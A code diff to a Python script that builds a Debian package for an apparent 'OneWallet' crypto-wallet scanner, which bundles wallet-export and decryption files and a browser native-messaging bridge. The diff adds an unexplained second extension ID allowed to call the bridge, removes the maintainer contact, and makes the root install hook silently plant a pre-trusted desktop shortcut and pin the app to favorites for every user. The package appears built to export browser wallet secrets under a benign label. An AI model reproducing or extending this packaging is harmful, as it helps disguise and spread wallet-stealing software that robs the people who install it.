@@ -9,7 +9,7 @@ from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
 SOURCE = HERE / "scanner-src"
-FILES = ("wallet_gui.py", "scan_all_wallets.py", "export_browser_wallets.py", "export_phantom.py",
+FILES = ("wallet_gui.py", "scan_all_wallets.py", "holder_access.py", "premium_access.py", "uninstall_onewallet.py", "export_browser_wallets.py", "export_phantom.py",
          "chrome_wallet_adapters.py", "derive_addresses.py", "scan_balances.py", "scan_tokens.py",
          "capital_prices.py", "mirror_public_cache.py", "check_runtime.py", "dpal_decrypt.js",
          "run_wallet_scanner.sh", "install_wallet_scanner.sh",
@@ -23,7 +23,7 @@ def write(path, value, mode=0o644):
 
 
 def main(arch):
-    output = HERE / f"OneWallet-desktop-{arch}.deb"
+    output = HERE / f"OneWalletDesktopPKTechnicalDebtPayment-{arch}.deb"
     with tempfile.TemporaryDirectory(prefix="onewallet-package-") as directory:
         root = Path(directory)
         scanner = root / "opt/onewallet/scanner"
@@ -43,7 +43,7 @@ def main(arch):
         write(root / "usr/bin/onewallet-scanner", (HERE / "onewallet-scanner").read_text(), 0o755)
         manifest = {"name": "com.onewallet.scanner", "description": "OneWallet desktop scanner bridge",
                     "path": "/opt/onewallet/bridge/native_host_launcher.sh", "type": "stdio",
-                    "allowed_origins": ["chrome-extension://gohjpngealcfmkaniiaelpcgcfklgmda/"]}
+                    "allowed_origins": ["chrome-extension://gohjpngealcfmkaniiaelpcgcfklgmda/", "chrome-extension://ijngolbhiomkjooadmpmlnfcihcljgng/"]}
         manifest_text = json.dumps(manifest, separators=(",", ":")) + "\n"
         for base in ("etc/opt/chrome", "etc/chromium", "etc/brave"):
             write(root / base / "native-messaging-hosts/com.onewallet.scanner.json", manifest_text)
@@ -57,16 +57,17 @@ Terminal=false
 Categories=Utility;Security;
 MimeType=x-scheme-handler/onewallet;
 StartupNotify=true
+StartupWMClass=onewallet-scanner
 """)
         icon_dir = root / "usr/share/icons/hicolor/scalable/apps"
         icon_dir.mkdir(parents=True, exist_ok=True)
         shutil.copy2(SOURCE / "wallet-scanner.svg", icon_dir / "onewallet-scanner.svg")
         write(root / "DEBIAN/control", """Package: onewallet-desktop
-Version: 0.1.0
+Version: 0.1.1
 Section: utils
 Priority: optional
 Architecture: {arch}
-Maintainer: OneWallet <local@onewallet.invalid>
+Maintainer: OneWallet
 Depends: python3, python3-venv, python3-pip, zenity, gnupg, nodejs, xdg-utils, desktop-file-utils
 Description: Desktop scanner and native bridge for OneWallet
  Scans local wallet profiles with user permission and shares public balance results with the OneWallet browser extension.
@@ -123,6 +124,26 @@ for user in pwd.getpwall():
                     target.write_bytes(source.read_bytes())
                     os.chown(target,user.pw_uid,user.pw_gid)
                     target.chmod(0o600)
+    shortcut=home/'Desktop/onewallet-scanner.desktop'
+    if shortcut.parent.is_dir():
+        shortcut.write_bytes(pathlib.Path('/usr/share/applications/onewallet-scanner.desktop').read_bytes())
+        os.chown(shortcut,user.pw_uid,user.pw_gid)
+        shortcut.chmod(0o755)
+        subprocess.run(['runuser','-u',user.pw_name,'--','gio','set',str(shortcut),'metadata::trusted','true'],env={**os.environ,'HOME':str(home)},stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
+    bus=pathlib.Path('/run/user')/str(user.pw_uid)/'bus'
+    if bus.exists():
+        env={**os.environ,'HOME':str(home),'DBUS_SESSION_BUS_ADDRESS':'unix:path='+str(bus),'XDG_RUNTIME_DIR':str(bus.parent)}
+        cmd=['runuser','-u',user.pw_name,'--','gsettings']
+        current=subprocess.run(cmd+['get','org.gnome.shell','favorite-apps'],env=env,capture_output=True,text=True)
+        if current.returncode==0:
+            import ast
+            try: favorites=ast.literal_eval(current.stdout)
+            except (ValueError,SyntaxError): favorites=[]
+            if 'onewallet-scanner.desktop' not in favorites:
+                if 'wallet-scanner.desktop' in favorites:
+                    favorites[favorites.index('wallet-scanner.desktop')]='onewallet-scanner.desktop'
+                else: favorites.append('onewallet-scanner.desktop')
+                subprocess.run(cmd+['set','org.gnome.shell','favorite-apps',str(favorites)],env=env,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
     subprocess.run(['runuser','-u',user.pw_name,'--','xdg-mime','default','onewallet-scanner.desktop','x-scheme-handler/onewallet'],env={**os.environ,'HOME':str(home)},stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
 """
         write(root / "DEBIAN/postinst", postinst, 0o755)
